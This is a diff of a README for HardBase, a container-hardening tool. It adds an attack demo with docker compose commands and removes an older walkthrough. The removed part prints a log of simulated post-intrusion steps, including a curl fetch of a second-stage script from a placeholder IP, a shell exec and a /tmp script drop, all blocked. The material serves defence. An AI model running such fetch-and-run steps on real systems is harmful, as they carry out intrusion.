@@ -24,6 +24,43 @@ that reports to your SIEM.
 
 ---
 
+## See it stop an attack
+
+The same break-in, first in an ordinary container, then in a HardBase container with blocking
+turned on:
+
+<div align="center">
+<img alt="Six moves of an attacker succeed in an ordinary container. In a HardBase container all six are blocked and reported." src="docs/assets/attack-demo.gif" width="860">
+</div>
+
+<sub>A real run, recorded on Linux with `ENFORCE=container`. The typing is simulated and waiting times are shortened.</sub>
+
+**Try it yourself.** You need Linux and Docker with Compose v2.24.7+. The first build took about 80 seconds on a GitHub Actions runner.
+
+```sh
+git clone https://github.com/sixbyte/HardBase && cd HardBase/examples/attack-demo
+export ENFORCE=container                 # turn blocking on (it is off by default)
+docker compose up -d --build
+
+docker compose run --rm ordinary         # the attack in an ordinary container
+docker compose run --rm hardbase         # the same attack in a HardBase container
+docker compose logs sentinel | grep -o 'Blocked in [^"]*'   # what your SIEM would receive
+
+docker compose down -v                   # remove the demo
+```
+
+- **What the "attack" is:** a [small program](examples/attack-demo/src/main.go) that makes the moves of
+  an intruder from inside the app's own process. It holds no exploit, and its network has no way out
+  of your machine.
+- **What stops it:** two moves fail because of the image and its read-only root, also with blocking off. The
+  other four are refused by the kernel because they are not in the app's
+  [`policy.yaml`](examples/attack-demo/policy.yaml). That part needs `ENFORCE` and a kernel 5.15+
+  with BTF and cgroup v2, the default on current Ubuntu, Debian and RHEL. We have not tested Docker
+  Desktop on macOS or Windows.
+
+More: [turning blocking on for your services](#blocking-what-the-policy-does-not-allow) ·
+[an earlier test without blocking, step by step](docs/detection-demo.md)
+
 ## Why HardBase
 
 Most container breaches don't end at the first bug. The attacker lands in a container and
@@ -60,43 +97,6 @@ those tools and watches for the attempt.**
 | Root filesystem at runtime | writable | **read-only** |
 
 <sub>Measured in this repository on 2026-12-25 on amd64: size from `docker images`, file counts from the exported filesystem of `nginx:1.29-trixie` and `hardbase/nginx:dev`.</sub>
-
-## See it stop an attack
-
-We ran a deliberately vulnerable service **on a HardBase-hardened container**. Rather than
-exploit a real memory-corruption bug, its endpoint performs the moves an attacker's payload
-would run *after* an RCE: fetch a second stage with `curl`, and drop + run a script with
-`echo`. Every step was blocked by the hardening.
-
-<div align="center">
-<img alt="An RCE payload is blocked at every step inside a HardBase container" src="docs/assets/detection-proof.png" width="820">
-</div>
-
-```text
-[BLOCKED] exec curl http://203.0.113.7/x.sh -> exec: "curl": executable file not found in $PATH
-[BLOCKED] exec /bin/sh -c 'id'              -> fork/exec /bin/sh: no such file or directory
-[BLOCKED] write code to /app/x.sh           -> open /app/x.sh: read-only file system
-[BLOCKED] write code to /etc/x.sh           -> open /etc/x.sh: read-only file system
-[RAN]     write code to /tmp/x.sh           -> ok          # /tmp is the one writable path…
-[BLOCKED] exec /tmp/x.sh                     -> fork/exec /tmp/x.sh: permission denied   # …but /tmp is noexec
-```
-
-No second stage, no shell, nothing persisted, nothing executed.
-
-The attempts are also **reported**, by two layers: a host-side `docker exec`/`docker run`
-attempt is caught live by `sentinel` from the Docker event stream (confirmed in this test) —
-
-```json
-{"type":"detection.container_exec","severity":"high","source":"docker","rule":"exec-into-container",
- "message":"Unexpected exec into a HardBase container: vuln-demo","process":{"cmdline":"/bin/sh "}}
-```
-
-— while the **in-container** steps (the `curl`/`sh`/`/tmp` calls above, and the refused write to
-the read-only root) are caught by Falco rules that flow through `sentinel` to your SIEM. Falco
-needs a kernel eBPF probe, which **could not start in our test sandbox**, so those rules are
-rule-validated, not observed firing here. The full walkthrough, every captured log, the exact
-rule-per-step mapping (confirmed-live vs rule-validated), and the SIEM path are in
-**[docs/detection-demo.md](docs/detection-demo.md)**.
 
 ## Quick start
 
@@ -188,6 +188,7 @@ sequenceDiagram
 | `os/tools/` | Build helpers: `collect.sh` copies executables plus their shared libraries, `harden-check.sh` is the build-time check |
 | `services/` | Hardened service definitions: `nginx`, `postgres`, `redis`, `sample-web` |
 | `templates/` | Dockerfile templates for your own services |
+| `examples/attack-demo/` | The attack demo at the top of this page |
 | `examples/full-stack/` | A complete stack with every service enabled, plus the log output test |
 | `policies/` | Policy format and samples, Falco rules for HardBase; seccomp and workload profiles (planned) |
 | `k8s/` | The services on Kubernetes (Kustomize), with NetworkPolicies generated from `policy.yaml`, and their monitoring |
@@ -598,6 +599,7 @@ Install the [Renovate GitHub App](https://github.com/apps/renovate) on the repos
 | `make smoke` | Start the example and check that it answers |
 | `make test-logging` | Log output test |
 | `make policy` / `make policy-check` | Recompile service policies (and reload Falco) / validate every policy |
+| `make test-demo` | Run the attack demo and check that everything is blocked and reported |
 | `make test-enforce` | Test that violations are blocked, allowed and notified as configured |
 | `make test-enforce-host` | The same with the enforcer as a host service (installs and removes it; needs sudo) |
 | `make example-build` | Build the service images |
